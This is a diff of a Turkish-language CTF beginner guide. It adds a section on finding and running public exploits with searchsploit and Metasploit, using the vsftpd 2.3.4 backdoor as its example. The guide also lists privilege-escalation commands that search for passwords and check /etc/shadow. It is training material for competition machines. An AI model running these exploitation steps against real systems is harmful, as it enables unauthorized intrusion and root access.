@@ -148,21 +148,7 @@ ssh -i id_rsa kullanici@$IP
 
 Parola sorarsa → [Misc rehberi, Parolalı dosyalar](Misc.md#2-parolalı-dosyalar) (`ssh2john`)
 
-**4. Eski sürüm gördüysen** adını ve sürümünü arat:
-
-```bash
-searchsploit vsftpd 2.3.4
-```
-
-Google'a da `vsftpd 2.3.4 exploit` gibi yaz. Metasploit'te hazırsa:
-
-```text
-msfconsole
-search vsftpd 2.3.4
-use 0
-set RHOSTS 192.168.56.102
-run
-```
+**4. nmap eski bir sürüm gösterdiyse** hazır exploit ara → [5.1. searchsploit](#51-searchsploit-hazır-exploit-bul-ve-kullan)
 
 **5. Sitede komut çalıştırabiliyorsan** ([Command Injection](Web.md#43-command-injection)) önce şunları oku; çoğu zaman SSH parolasını bulursun:
 
@@ -181,6 +167,99 @@ Ekran bozuksa veya `su` çalışmıyorsa:
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
 
+### 5.1. searchsploit: Hazır exploit bul ve kullan
+
+Kali'de hazır gelir, **internetsiz çalışır**. Exploit yazmazsın; bulur, kopyalar, okur, çalıştırırsın.
+
+**Örnek:** nmap çıktısında `21/tcp open ftp vsftpd 2.3.4` gördün.
+
+**1. Ara.** Program adı ve sürümü yaz:
+
+```bash
+searchsploit vsftpd 2.3.4
+```
+
+Çıktı buna benzer:
+
+```text
+vsftpd 2.3.4 - Backdoor Command Execution              | unix/remote/49757.py
+vsftpd 2.3.4 - Backdoor Command Execution (Metasploit) | unix/remote/17491.rb
+```
+
+Sağdaki sayı exploit'in numarasıdır. `(Metasploit)` yazan `.rb` dosyasını kopyalama, Metasploit'ten çalıştır (aşağıda).
+
+**2. Bulunduğun klasöre kopyala:**
+
+```bash
+searchsploit -m 49757
+ls
+```
+
+**3. Oku.** Nasıl çalıştırılacağı genelde ilk satırlarda veya `usage` kelimesinin yanında yazar:
+
+```bash
+head -40 49757.py
+grep -inE 'usage|argv|add_argument|import' 49757.py
+```
+
+**4. Çalıştır.** Bu exploit yalnızca hedefin adresini ister:
+
+```bash
+python3 49757.py $IP
+```
+
+Bağlandıysa `id` yaz. `uid=0(root)` görürsen doğrudan root oldun.
+
+**Aynısı Metasploit ile** (kopyalama gerekmez):
+
+```text
+msfconsole
+search vsftpd 2.3.4
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 192.168.56.102
+run
+```
+
+**Aramada işine yarayanlar:**
+
+| Komut | Ne yapar? |
+|---|---|
+| `searchsploit apache 2.4.49` | Ad ve sürümle arar |
+| `searchsploit -t wordpress plugin` | Yalnızca başlıkta arar |
+| `searchsploit --cve 2021-41773` | CVE numarasıyla arar |
+| `searchsploit -x 49757` | Kopyalamadan okur (`q` ile çık) |
+| `searchsploit -m 49757` | Bulunduğun klasöre kopyalar |
+
+Sonuç çıkmazsa sürümü kısalt: `2.3.4` yerine `2.3`, sonra yalnızca program adı.
+
+**Listeden hangisini seçeyim?**
+
+- Yol `remote` ise dışarıdan **girmek** içindir. `local` ise içerideyken **root olmak** içindir. `webapps` web sitesi içindir. `dos` yalnızca çökertir, işine yaramaz.
+- Sürüm nmap'te gördüğünle aynı olsun.
+- `.py` ve `.sh` kolaydır; `.c` dosyası önce derlenir.
+
+**Dosya türüne göre çalıştırma:**
+
+| Uzantı | Komut |
+|---|---|
+| `.py` | `python3 dosya.py` |
+| `.sh` | `bash dosya.sh` |
+| `.c` | `gcc dosya.c -o exp`, sonra `./exp` |
+| `.rb` | Metasploit'te adını ara |
+| `.txt` | Oku, içindeki adımları elle uygula |
+
+**Hata verirse:**
+
+| Hata | Çözüm |
+|---|---|
+| `No module named 'telnetlib'` | `pip install standard-telnetlib --break-system-packages` |
+| `No module named 'xyz'` | `pip install xyz --break-system-packages` |
+| `Missing parentheses in call to 'print'` | Eski Python 2 betiği: `python2 dosya.py` dene veya listeden başka exploit seç |
+| `bad interpreter: ^M` | `sudo apt install dos2unix`, sonra `dos2unix dosya` |
+| Hiçbir şey olmadı | Dosyanın içindeki IP ve kapı değerlerini `nano dosya.py` ile değiştir, tekrar dene |
+
+> İnternetten veya listeden aldığın dosyayı çalıştırmadan önce mutlaka oku. Yalnızca yarışmanın verdiği makinede kullan. `local` exploit'ler makineyi çökertebilir, önce snapshot al.
+
 ## 6. Root ol (yetki yükseltme)
 
 Sırayla yapıştır. Bir şey bulunca dur ve onu dene.
@@ -196,7 +275,7 @@ Sırayla yapıştır. Bir şey bulunca dur ve onu dene.
 | 7 | `grep -rniE 'pass' /var/www 2>/dev/null` | Veritabanı parolası. **Aynısını `su root` ile dene** |
 | 8 | `ls -la /etc/passwd /etc/shadow` | Yazma veya okuma iznin var mı? |
 | 9 | `ss -tlnp` | Yalnızca içeriden açık servis |
-| 10 | `uname -a; cat /etc/os-release` | Çok eski sistem → `searchsploit linux kernel SÜRÜM` |
+| 10 | `uname -a; cat /etc/os-release` | Çok eski sistem → `searchsploit linux kernel SÜRÜM` ([nasıl?](#51-searchsploit-hazır-exploit-bul-ve-kullan)) |
 
 Her adımın ayrıntısı: [Linux rehberi, Yetki yükseltme](Linux.md#4-yetki-yükseltme)
 
